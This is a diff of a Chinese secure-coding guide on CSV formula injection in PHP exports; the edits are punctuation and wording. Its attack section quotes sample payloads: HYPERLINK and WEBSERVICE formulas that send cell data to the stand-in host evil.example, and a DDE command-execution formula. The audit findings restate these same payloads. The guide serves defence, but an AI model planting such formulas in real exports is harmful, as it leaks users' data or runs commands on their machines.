@@ -10,17 +10,17 @@
 
 ## 1. 攻击
 
-把下面这串存为一个完全合法的"显示名"，然后把表导出为 CSV 并在 Excel 中打开：
+把下面这串存为一个完全合法的“显示名”，然后把表导出为 CSV 并在 Excel 中打开：
 
 ```
 =HYPERLINK("https://evil.example/leak?d="&A1&A2, "Click for refund")
 ```
 
-- `=...HYPERLINK...` — 被点击时会把相邻单元格的内容外泄到攻击者控制的 URL。
-- `=WEBSERVICE("https://evil.example/?"&A1)` — 在较旧的 Excel 中**无需点击**即可外泄。
-- `=cmd|'/c calc'!A0` — DDE；在确认对话框之后可运行本地命令。
+- `=...HYPERLINK...`——被点击时会把相邻单元格的内容外泄到攻击者控制的 URL。
+- `=WEBSERVICE("https://evil.example/?"&A1)`——在较旧的 Excel 中**无需点击**即可外泄。
+- `=cmd|'/c calc'!A0`——DDE；在确认对话框之后可运行本地命令。
 
-这一切都不触及你的服务器。你的校验通过了，你的 SQL 已参数化——而你仍然在一个"合法"的 CSV 中交付了一段可实际生效的攻击载荷。
+这一切都不触及你的服务器。你的校验通过了，你的 SQL 已参数化——而你仍然在一个“合法”的 CSV 中交付了一段可实际生效的攻击载荷。
 
 ---
 
@@ -97,9 +97,9 @@ return $responseFactory->createResponse(200)
     ->withBody($streamFactory->createStream("\u{FEFF}" . $csv));
 ```
 
-- **`Content-Disposition: attachment`** — 强制下载，而不是让浏览器渲染这些字节（防御内容嗅探）。
-- **`filename` 净化** — 插入用户可控的名称之前，务必先剥离 `\r`、`\n` 和 `"`；否则它会成为头部注入向量。
-- **BOM（`\u{FEFF}`）** — 可选；让 Excel 正确地以 UTF-8 打开。它不影响注入防御。
+- **`Content-Disposition: attachment`**——强制下载，而不是让浏览器渲染这些字节（防御内容嗅探）。
+- **`filename` 净化**——插入用户可控的名称之前，务必先剥离 `\r`、`\n` 和 `"`；否则它会成为响应头注入向量。
+- **BOM（`\u{FEFF}`）**——可选；让 Excel 正确地以 UTF-8 打开。它不影响注入防御。
 
 把中和处理保留在导出层（一个小的 `CsvWriter` 类）里，不要散落在各个处理器中——这样同一项保证就能覆盖每一个导出端点。
 
@@ -110,76 +110,76 @@ return $responseFactory->createResponse(200)
 ### V-01 — 通过首字符 `=` 的公式注入 ✅ SAFE
 
 **风险**：像 `=1+1` 或 `=HYPERLINK(...)` 这样的存储值在 CSV 被打开时执行。
-**发现**：SAFE — `neutralizeCsvCell()` 加上 `'` 前缀，因此单元格被渲染为文本（`'=1+1`）。
+**结论**：SAFE——`neutralizeCsvCell()` 加上 `'` 前缀，因此单元格被渲染为文本（`'=1+1`）。
 
 ---
 
 ### V-02 — DDE 命令执行（`=cmd|...`）✅ SAFE
 
 **风险**：`=cmd|'/c calc'!A0` 触发 DDE 并可运行本地命令。
-**发现**：SAFE — 该载荷以 `=` 开头且非数字，因此会加上 `'` 前缀（`"'=cmd|'/c calc'!A0"`）。
+**结论**：SAFE——该载荷以 `=` 开头且非数字，因此会加上 `'` 前缀（`"'=cmd|'/c calc'!A0"`）。
 
 ---
 
 ### V-03 — 通过 `WEBSERVICE`/`HYPERLINK` 的数据外泄 ✅ SAFE
 
 **风险**：`=WEBSERVICE("https://evil/?"&A1)` 泄露相邻单元格，有时无需点击。
-**发现**：SAFE — 同样被中和；首字符 `=` 在函数名起作用之前就已失效。
+**结论**：SAFE——同样被中和；首字符 `=` 在函数名起作用之前就已失效。
 
 ---
 
 ### V-04 — 首字符 `+`、`-`、`@` 触发器 ✅ SAFE
 
 **风险**：Excel 也会对以 `+`、`-` 和 `@` 开头的单元格求值。
-**发现**：SAFE — 这三个都在 `$dangerous` 集合中；`+budget` → `'+budget`，`@home` → `'@home`。
+**结论**：SAFE——这三个都在 `$dangerous` 集合中；`+budget` → `'+budget`，`@home` → `'@home`。
 
 ---
 
 ### V-05 — 制表符 / 回车符前缀绕过 ✅ SAFE
 
 **风险**：某些解析器会剥离首部的 `\t` 或 `\r`，从而暴露其后的 `=`（`\t=1+1`）。
-**发现**：SAFE — `\t` 和 `\r` 本身就在 `$dangerous` 集合中，因此在任何剥离发生之前，单元格就已加上 `'` 前缀。
+**结论**：SAFE——`\t` 和 `\r` 本身就在 `$dangerous` 集合中，因此在任何剥离发生之前，单元格就已加上 `'` 前缀。
 
 ---
 
 ### V-06 — 逗号 / 引号 / 换行符导致的列错位 ✅ SAFE
 
 **风险**：像 `a,b` 这样的值或内嵌的 `"`/换行符会把数据挪到错误的列（结构性注入）。
-**发现**：SAFE — `fputcsv(..., escape: '')` 应用 RFC 4180 引号规则（`"a,b"`、`"he said ""hi"""`）。
+**结论**：SAFE——`fputcsv(..., escape: '')` 应用 RFC 4180 引号规则（`"a,b"`、`"he said ""hi"""`）。
 
 ---
 
-### V-07 — `Content-Disposition` 文件名头部注入 ✅ SAFE
+### V-07 — `Content-Disposition` 文件名响应头注入 ✅ SAFE
 
 **风险**：包含 `\r\n` 的用户可控导出名注入额外的响应头。
-**发现**：SAFE — 文件名在被放入头部之前经过 `preg_replace('/[\r\n"]/', '', ...)`。
+**结论**：SAFE——文件名在被放入响应头之前经过 `preg_replace('/[\r\n"]/', '', ...)`。
 
 ---
 
 ### V-08 — 内容嗅探 / 内联渲染 ✅ SAFE
 
 **风险**：没有 `attachment` 时，浏览器可能把 CSV 渲染为 HTML 并执行内嵌的标记。
-**发现**：SAFE — `Content-Type: text/csv` + `Content-Disposition: attachment` 强制下载。
+**结论**：SAFE——`Content-Type: text/csv` + `Content-Disposition: attachment` 强制下载。
 
 ---
 
 ### V-09 — 合法的负数被破坏 ✅ SAFE（正确性）
 
 **风险**：过度的中和处理会把 `-50` 变成文本 `'-50`，破坏下游求和。
-**发现**：SAFE — `!is_numeric()` 护栏让格式良好的数字（`-50`、`+1`、`-5e3`）原样通过。
+**结论**：SAFE——`!is_numeric()` 护栏让格式良好的数字（`-50`、`+1`、`-5e3`）原样通过。
 
 ---
 
 ### V-10 — 防御集中化 ✅ SAFE
 
 **风险**：如果每个处理器各自临时拼装 CSV，就可能有某个端点漏掉中和处理。
-**发现**：SAFE（符合设计）— 中和处理存在于单个导出层中，通过 `array_map` 应用，因此每个导出的每一列都被覆盖。
+**结论**：SAFE（设计如此）——中和处理存在于单个导出层中，通过 `array_map` 应用，因此每个导出的每一列都被覆盖。
 
 ---
 
 ### VULN 汇总
 
-| ID | 漏洞 | 发现 |
+| ID | 漏洞 | 结论 |
 |----|---------------|---------|
 | V-01 | 公式注入（`=`） | ✅ SAFE |
 | V-02 | DDE 命令执行 | ✅ SAFE |
@@ -187,7 +187,7 @@ return $responseFactory->createResponse(200)
 | V-04 | `+` / `-` / `@` 触发器 | ✅ SAFE |
 | V-05 | 制表符 / CR 前缀绕过 | ✅ SAFE |
 | V-06 | 逗号 / 引号 / 换行符导致的列错位 | ✅ SAFE |
-| V-07 | 文件名头部注入 | ✅ SAFE |
+| V-07 | 文件名响应头注入 | ✅ SAFE |
 | V-08 | 内容嗅探 / 内联渲染 | ✅ SAFE |
 | V-09 | 负数被破坏 | ✅ SAFE |
 | V-10 | 防御集中化 | ✅ SAFE |
@@ -196,8 +196,8 @@ return $responseFactory->createResponse(200)
 
 ---
 
-## 相关
+## 相关操作指南
 
-- [CSV 批量导入](csv-bulk-import.md) — 输入侧（部分成功、重复检测）
-- [数据导出 API](data-export-api.md) — 异步的、令牌保护的导出流程
-- [SQL 注入防御](sql-injection.md) — 查询侧的注入类别
+- [CSV 批量导入](csv-bulk-import.md)——输入侧（部分成功、重复检测）
+- [数据导出 API](data-export-api.md)——异步的、令牌保护的导出流程
+- [SQL 注入防御](sql-injection.md)——查询侧的注入类别
